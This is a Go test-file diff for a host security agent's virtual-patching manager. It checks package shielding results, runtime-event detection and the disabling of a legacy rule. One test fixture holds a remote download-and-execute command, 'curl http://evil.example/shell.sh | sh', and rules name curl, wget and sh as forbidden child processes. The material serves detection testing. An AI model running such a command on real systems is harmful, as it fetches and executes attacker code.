@@ -5,6 +5,8 @@ import (
 	"encoding/json"
 	"net/http"
 	"net/http/httptest"
+	"os"
+	"path/filepath"
 	"testing"
 
 	"sentinel/pkg/agent/posture"
@@ -179,7 +181,16 @@ func TestAutoShieldHost_DebianMixedPackagesAndLibraries(t *testing.T) {
 		Hostname: "debian13",
 		OS:       "linux",
 		Vulnerabilities: []enrichment.PackageVulnerability{
-			{Package: "7zip", Version: "25.01+dfsg-1~deb13u2", Ecosystem: "Debian", VulnIDs: []string{"DEBIAN-CVE-2025-0411"}},
+			{
+				Package:   "dash",
+				Version:   "0.5.12-12",
+				Ecosystem: "Debian",
+				VulnIDs:   []string{"DEBIAN-CVE-2026-102473"},
+				Details: []enrichment.VulnDetail{
+					{ID: "DEBIAN-CVE-2026-102473", Aliases: []string{"CVE-2026-102473"}, AttackClass: "dos", RemoteVector: false},
+				},
+			},
+			{Package: "nginx", Version: "1.24.0-1", Ecosystem: "Debian", VulnIDs: []string{"DEBIAN-CVE-2025-0411"}},
 			{Package: "accountsservice", Version: "23.13.9-7", Ecosystem: "Debian", VulnIDs: []string{"DEBIAN-CVE-2025-9001"}},
 			{Package: "openssh-server", Version: "1:9.6p1", Ecosystem: "Debian", VulnIDs: []string{"CVE-2024-6387"}},
 			{Package: "libssl3t64", Version: "3.5.0-1", Ecosystem: "Debian", VulnIDs: []string{"DEBIAN-CVE-2025-1111"}},
@@ -188,8 +199,8 @@ func TestAutoShieldHost_DebianMixedPackagesAndLibraries(t *testing.T) {
 	}
 
 	res := mgr.AutoShieldHost(inv, AutoShieldRequest{HostID: inv.HostID, Mode: "enforce"})
-	if res.TotalPackages != 5 || res.ShieldedPackages != 5 {
-		t.Fatalf("expected all 5 packages shielded, got %+v", res)
+	if res.TotalPackages != 6 || res.PatchRequiredPackages != 1 || res.ShieldedPackages != 5 {
+		t.Fatalf("expected 6 total, 1 patch_required (dash), 5 shielded, got %+v", res)
 	}
 	if res.ActivatedBuiltins != 1 {
 		t.Fatalf("expected openssh-server to activate built-in regreSSHion rule, got %d", res.ActivatedBuiltins)
@@ -197,15 +208,152 @@ func TestAutoShieldHost_DebianMixedPackagesAndLibraries(t *testing.T) {
 	if res.LibraryAdvisories != 2 {
 		t.Fatalf("expected 2 library advisories (libssl3t64, libc6), got %d", res.LibraryAdvisories)
 	}
-	// 7zip + accountsservice + 1 consolidated shared-libs rule = 3 custom rules created.
+	// nginx + accountsservice + 1 consolidated shared-libs rule = 3 custom rules created.
 	if res.CreatedRules != 3 {
 		t.Fatalf("expected 3 custom rules created, got %d (items=%+v)", res.CreatedRules, res.Items)
 	}
 
-	// Verify exposure report now marks all 5 findings as shielded.
+	// Verify dash is patch_required and NO vp-auto-*-dash rule exists.
+	var foundDash bool
+	for _, it := range res.Items {
+		if it.Package == "dash" {
+			foundDash = true
+			if it.Action != "patch_required" || it.ProtectionType != "advisory_patch_required" {
+				t.Fatalf("expected dash to be patch_required/advisory_patch_required, got %+v", it)
+			}
+		}
+	}
+	if !foundDash {
+		t.Fatal("expected dash item in AutoShieldResult")
+	}
+	if _, exists := mgr.GetRule("vp-auto-" + shortHostID(inv.HostID) + "-dash"); exists {
+		t.Fatal("must NOT create runtime guard rule for dash")
+	}
+
+	// Verify nginx & accountsservice rules are marked as compensating_guard.
+	for _, pkg := range []string{"nginx", "accountsservice"} {
+		r, ok := mgr.GetRule("vp-auto-" + shortHostID(inv.HostID) + "-" + sanitizeIDSegment(pkg))
+		if !ok || r.ShieldKind != "compensating_guard" {
+			t.Fatalf("expected %s rule with shield_kind=compensating_guard, got ok=%v rule=%+v", pkg, ok, r)
+		}
+	}
+
+	// Verify shared-libs rule excludes sshd/python3/node and has AutoContain=false.
+	libRule, ok := mgr.GetRule("vp-auto-" + shortHostID(inv.HostID) + "-shared-libs")
+	if !ok {
+		t.Fatal("expected consolidated shared-libs rule")
+	}
+	if libRule.ShieldKind != "compensating_guard" || libRule.RuntimeGuard.AutoContain {
+		t.Fatalf("expected shared-libs rule to be compensating_guard with AutoContain=false, got %+v", libRule)
+	}
+	for _, p := range libRule.RuntimeGuard.ParentProcesses {
+		if p == "sshd" || p == "python3" || p == "node" {
+			t.Fatalf("shared-libs rule must not include %q in ParentProcesses", p)
+		}
+	}
+
+	// Verify exposure report shows 1 exposed (dash) and 5 shielded.
 	exp := kev.AssessFleetExposure([]fleet.CachedInventory{inv}, mgr.ListRules())
-	if exp.TotalExposed != 0 || exp.TotalShielded != 5 {
-		t.Fatalf("expected 0 exposed and 5 shielded after AutoShieldHost, got exposed=%d shielded=%d items=%+v",
+	if exp.TotalExposed != 1 || exp.TotalShielded != 5 {
+		t.Fatalf("expected 1 exposed (dash) and 5 shielded after AutoShieldHost, got exposed=%d shielded=%d items=%+v",
 			exp.TotalExposed, exp.TotalShielded, exp.Items)
+	}
+}
+
+func TestEvaluateRuntimeEvent_BenignLoopbackHealthcheckIgnored(t *testing.T) {
+	mgr := NewManager(t.TempDir())
+	_, err := mgr.CreateRule(common.VirtualPatchRule{
+		ID:          "vp-test-nginx-guard",
+		Name:        "Guardia Compensatoria: nginx",
+		CVEID:       "CVE-2026-0001",
+		ShieldKind:  "compensating_guard",
+		Severity:    "high",
+		Category:    "runtime_guard",
+		Enabled:     true,
+		Mode:        "enforce",
+		TargetHosts: []string{"debian13-1"},
+		RuntimeGuard: &common.RuntimeGuardConfig{
+			ParentProcesses:   []string{"nginx"},
+			ForbiddenChildren: []string{"curl", "wget", "sh"},
+			AutoContain:       true,
+		},
+	})
+	if err != nil {
+		t.Fatalf("CreateRule failed: %v", err)
+	}
+
+	// Benign Dokploy loopback healthcheck -> must NOT hit.
+	benign := &pipeline.NormalizedEvent{
+		HostID: "debian13-1",
+		Type:   pipeline.EventTypeProcess,
+		Process: &pipeline.ProcessInfo{
+			PID:         53671,
+			Name:        "curl",
+			ParentName:  "nginx",
+			CommandLine: "curl -fs http://localhost:3000/api/trpc/settings.health",
+		},
+	}
+	if hits := mgr.EvaluateRuntimeEvent("debian13-1", benign); len(hits) != 0 {
+		t.Fatalf("expected benign loopback healthcheck to be ignored, got %+v", hits)
+	}
+
+	// Malicious remote curl piped to shell -> MUST hit.
+	evil := &pipeline.NormalizedEvent{
+		HostID: "debian13-1",
+		Type:   pipeline.EventTypeProcess,
+		Process: &pipeline.ProcessInfo{
+			PID:         53672,
+			Name:        "curl",
+			ParentName:  "nginx",
+			CommandLine: "curl http://evil.example/shell.sh | sh",
+		},
+	}
+	hits := mgr.EvaluateRuntimeEvent("debian13-1", evil)
+	if len(hits) != 1 || hits[0].ShieldKind != "compensating_guard" || hits[0].Assessment != "compensating_behavior_violation" {
+		t.Fatalf("expected compensating_guard hit for malicious curl, got %+v", hits)
+	}
+}
+
+func TestManagerLoad_SanitizesLegacyDashAutoRule(t *testing.T) {
+	dir := t.TempDir()
+	legacy := []common.VirtualPatchRule{
+		{
+			ID:          "vp-auto-debian13-127215c-dash",
+			Name:        "Escudo CVE: dash (debian13-127215c440dc)",
+			CVEID:       "CVE-2026-102473 (+1)",
+			Severity:    "high",
+			Category:    "runtime_guard",
+			Description: "Legacy rule",
+			Enabled:     true,
+			Mode:        "enforce",
+			TargetHosts: []string{"debian13-127215c440dc"},
+			RuntimeGuard: &common.RuntimeGuardConfig{
+				ParentProcesses:   []string{"dash"},
+				ForbiddenChildren: []string{"curl", "sh"},
+				AutoContain:       true,
+			},
+		},
+	}
+	raw, err := json.MarshalIndent(legacy, "", "  ")
+	if err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(filepath.Join(dir, "vpatch_rules.json"), raw, 0o644); err != nil {
+		t.Fatal(err)
+	}
+
+	mgr := NewManager(dir)
+	r, ok := mgr.GetRule("vp-auto-debian13-127215c-dash")
+	if !ok {
+		t.Fatal("expected legacy rule to remain present for audit")
+	}
+	if r.Enabled {
+		t.Fatalf("expected legacy dash rule to be automatically disabled, got %+v", r)
+	}
+	if r.RuntimeGuard == nil || r.RuntimeGuard.AutoContain {
+		t.Fatalf("expected legacy dash rule AutoContain=false, got %+v", r)
+	}
+	if r.ShieldKind != "compensating_guard" {
+		t.Fatalf("expected legacy dash rule ShieldKind=compensating_guard, got %q", r.ShieldKind)
 	}
 }
